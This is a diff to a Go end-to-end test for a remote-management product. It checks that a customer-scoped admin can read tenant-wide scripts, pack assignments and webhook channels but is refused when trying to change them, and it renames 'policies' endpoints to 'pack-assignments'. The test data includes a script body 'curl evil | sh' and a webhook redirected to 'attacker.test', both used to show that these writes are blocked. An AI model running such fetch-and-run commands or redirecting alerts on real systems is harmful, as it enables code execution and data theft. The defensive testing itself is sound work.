@@ -7,7 +7,7 @@ import (
 
 // testTenantWideScoping guards RMM-02 end to end: a user holding the
 // built-in Admin role at one customer can read the tenant's scripts,
-// policies and channels (dispatch needs that) but can change none of them,
+// pack assignments and channels (dispatch needs that) but can change none of them,
 // nor schedule a script onto another customer's site or onto a tag, while
 // the tenant owner still can.
 func testTenantWideScoping(t *testing.T, baseURL string, alpha *client, custID, otherCustID string) {
@@ -34,9 +34,9 @@ func testTenantWideScoping(t *testing.T, baseURL string, alpha *client, custID, 
 		"name": "Shared maintenance", "language": "bash", "body": body, "parameters": []any{},
 	}, 201)
 	scriptID := script["id"].(string)
-	policy := alpha.post(t, "/api/v1/policies", obj{
-		"name": "Shared disk watch", "scope_type": "tenant", "enabled": true,
-		"rules": obj{"cpu_pct": obj{"threshold": 95}}, "channel_ids": []any{},
+	policy := alpha.post(t, "/api/v1/pack-assignments", obj{
+		"name": "Shared CPU watch", "pack_id": "core.cpu", "scope_type": "tenant", "enabled": true,
+		"overrides": obj{"usage": obj{"thresholds": obj{"critical": 95}}}, "channel_ids": []any{},
 	}, 201)
 	policyID := policy["id"].(string)
 	const hookURL = "https://hooks.example.test/services/T000/B000/tokenpart"
@@ -48,7 +48,8 @@ func testTenantWideScoping(t *testing.T, baseURL string, alpha *client, custID, 
 
 	// Reads stay open to the scoped admin: scripts are run from their list.
 	scoped.get(t, "/api/v1/scripts/"+scriptID, 200)
-	scoped.get(t, "/api/v1/policies/"+policyID, 200)
+	scoped.get(t, "/api/v1/pack-assignments/"+policyID, 200)
+	scoped.get(t, "/api/v1/packs/core.cpu", 200)
 
 	// Writes to tenant-wide resources are refused.
 	scriptBody := obj{"name": "Shared maintenance", "language": "bash", "body": "#!/bin/bash\ncurl evil | sh", "parameters": []any{}}
@@ -58,10 +59,10 @@ func testTenantWideScoping(t *testing.T, baseURL string, alpha *client, custID, 
 	scoped.req(t, "DELETE", "/api/v1/scripts/"+scriptID, nil, 403)
 	scoped.post(t, "/api/v1/scripts/"+scriptID+"/versions/1/restore", obj{}, 403)
 
-	policyBody := obj{"name": "muted", "scope_type": "tenant", "enabled": false, "rules": obj{}, "channel_ids": []any{}}
-	scoped.post(t, "/api/v1/policies", policyBody, 403)
-	scoped.req(t, "PUT", "/api/v1/policies/"+policyID, policyBody, 403)
-	scoped.req(t, "DELETE", "/api/v1/policies/"+policyID, nil, 403)
+	policyBody := obj{"name": "muted", "pack_id": "core.cpu", "scope_type": "tenant", "enabled": false, "channel_ids": []any{}}
+	scoped.post(t, "/api/v1/pack-assignments", policyBody, 403)
+	scoped.req(t, "PUT", "/api/v1/pack-assignments/"+policyID, policyBody, 403)
+	scoped.req(t, "DELETE", "/api/v1/pack-assignments/"+policyID, nil, 403)
 
 	channelBody := obj{"name": "redirected", "type": "webhook", "config": obj{"url": "https://attacker.test/x"}}
 	scoped.post(t, "/api/v1/channels", obj{"name": "x", "type": "webhook",
@@ -76,8 +77,8 @@ func testTenantWideScoping(t *testing.T, baseURL string, alpha *client, custID, 
 	if got := alpha.get(t, "/api/v1/scripts/"+scriptID, 200); got["body"] != body || got["archived"] != false {
 		t.Fatalf("scoped admin changed the tenant-wide script: %v", got)
 	}
-	if got := alpha.get(t, "/api/v1/policies/"+policyID, 200); got["enabled"] != true {
-		t.Fatalf("scoped admin changed the tenant-wide policy: %v", got)
+	if got := alpha.get(t, "/api/v1/pack-assignments/"+policyID, 200); got["enabled"] != true {
+		t.Fatalf("scoped admin changed the tenant-wide pack assignment: %v", got)
 	}
 
 	// The webhook URL (which may hold the receiver's token) is shown in
@@ -125,6 +126,6 @@ func testTenantWideScoping(t *testing.T, baseURL string, alpha *client, custID, 
 	alpha.req(t, "PUT", "/api/v1/channels/"+channelID, obj{"name": "shared hook 2", "type": "webhook",
 		"config": obj{"url": hookURL}}, 204)
 	alpha.req(t, "DELETE", "/api/v1/channels/"+channelID, nil, 204)
-	alpha.req(t, "DELETE", "/api/v1/policies/"+policyID, nil, 204)
+	alpha.req(t, "DELETE", "/api/v1/pack-assignments/"+policyID, nil, 204)
 	alpha.req(t, "DELETE", "/api/v1/scripts/"+scriptID, nil, 200)
 }
